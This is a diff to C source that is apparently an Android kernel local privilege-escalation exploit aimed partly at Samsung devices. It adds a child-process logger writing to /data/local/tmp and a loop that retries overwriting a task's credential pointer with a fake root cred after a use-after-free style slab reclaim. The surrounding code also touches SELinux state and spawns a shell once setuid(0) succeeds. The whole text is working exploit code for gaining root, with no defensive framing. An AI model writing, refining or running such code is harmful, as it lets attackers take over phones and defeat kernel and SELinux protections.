@@ -3894,6 +3894,38 @@ static void samsung_worker_setup(void)
         logf("[samsung] unshare failed errno=%d\n", errno);
 }
 
+/*
+ * The child's stdout may not reach the terminal (the parent runs it behind
+ * a pipe and the exec'd image can lose it), so the child also writes its
+ * progress to a file of its own.  The file channel cannot be lost: it is
+ * opened, written and closed at every step.
+ */
+static void child_note(const char *tag)
+{
+    char path[64], buf[256];
+    int fd, n;
+
+    char link[128];
+    ssize_t ll;
+
+    snprintf(path, sizeof(path), "/data/local/tmp/child_step.txt");
+    ll = readlink("/proc/self/fd/1", link, sizeof(link) - 1);
+    if (ll < 0)
+        ll = 0;
+    link[ll] = 0;
+    n = snprintf(buf, sizeof(buf), "%s uid=%d euid=%d sb=0x%x fd1=%s\n", tag,
+                 (int)syscall(SYS_getuid), (int)syscall(SYS_geteuid),
+                 (unsigned)syscall(SYS_prctl, 28, 0, 0, 0, 0), link);
+    if (n <= 0)
+        return;
+    fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (fd < 0)
+        return;
+    (void)write(fd, buf, (size_t)n);
+    (void)fsync(fd);
+    close(fd);
+}
+
 static int wait_child_main(const char *mode, int samsung)
 {
     struct child_report rep;
@@ -3913,6 +3945,7 @@ static int wait_child_main(const char *mode, int samsung)
     rep.euid = (int)syscall(SYS_geteuid);
     logf("[child] A woke uid=%d euid=%d mode=%s sb=0x%x\n", rep.uid, rep.euid,
          mode, (unsigned)syscall(SYS_prctl, 28, 0, 0, 0, 0));
+    child_note("A-woke");
     /*
      * Send the report the moment the child is alive.  The parent must
      * learn that the child survived the wake even if a later step
@@ -3921,6 +3954,7 @@ static int wait_child_main(const char *mode, int samsung)
     (void)write(4, &rep, sizeof(rep));
     close(4);
     logf("[child] A2 report sent uid=%d euid=%d\n", rep.uid, rep.euid);
+    child_note("B-report");
 
     if (!strcmp(mode, "fake"))
     {
@@ -3968,6 +4002,7 @@ static int wait_child_main(const char *mode, int samsung)
             logf("[fake] worker setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
                  rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid,
                  rep.rsuid);
+            child_note("F-worker");
             if (su != 0)
                 _exit(4);
             if (samsung)
@@ -4017,12 +4052,14 @@ static int wait_child_main(const char *mode, int samsung)
         long sg = syscall(SYS_setresgid, 0, 0, 0);
 
         logf("[child] B setresgid(0)=%ld errno=%d\n", sg, errno);
+        child_note("C-setresgid");
     }
     errno = 0;
     rep.setuid_ret = (int)syscall(SYS_setuid, 0);
     rep.setuid_errno = errno;
     logf("[child] C setuid(0)=%d errno=%d\n", rep.setuid_ret,
          rep.setuid_errno);
+    child_note("D-setuid");
     {
         uid_t ru = 0, eu = 0, su = 0;
 
@@ -4035,6 +4072,7 @@ static int wait_child_main(const char *mode, int samsung)
          rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
     log_proc_ids(getpid());
     logf("[child] E exec sh\n");
+    child_note("E-exec");
     if (rep.setuid_ret != 0 || rep.reuid != 0)
     {
         logf("[-] setuid(0) failed; not running a shell\n");
@@ -4501,10 +4539,34 @@ int main(int argc, char **argv)
          * *target while its own stores land on gid/suid, which
          * posix_cpu_timers_exit then zeroes.  euid and the capability set
          * are never touched, so only uid needs the explicit repair write.
+         *
+         * A plant only proves that the victim slab was reclaimed; the stale
+         * rb_erase may have run before our payload was in place.  The child
+         * is still blocked on the go pipe, so its /proc uid is the ground
+         * truth: retry the cred swap until the child really runs as uid 0.
          */
-        if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
-                        raw, &fc))
-            park_forever("fake cred write failed");
+        {
+            int published = 0;
+
+            for (int a = 0; a < 4 && !published; a++)
+            {
+                if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
+                                raw, &fc))
+                    park_forever("fake cred write failed");
+                logf("[+] fake cred A=%#llx attempt %d/4\n", fc.A, a + 1);
+                usleep(400000);
+                if (proc_uid_at(C, 0) == 0)
+                {
+                    published = 1;
+                    break;
+                }
+                logf("[!] fake cred not published yet (child uid=%d); "
+                     "retrying\n", proc_uid_at(C, 0));
+            }
+            if (!published)
+                park_forever("fake cred never published");
+            logf("[+] fake cred published, child uid=0\n");
+        }
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
         /*
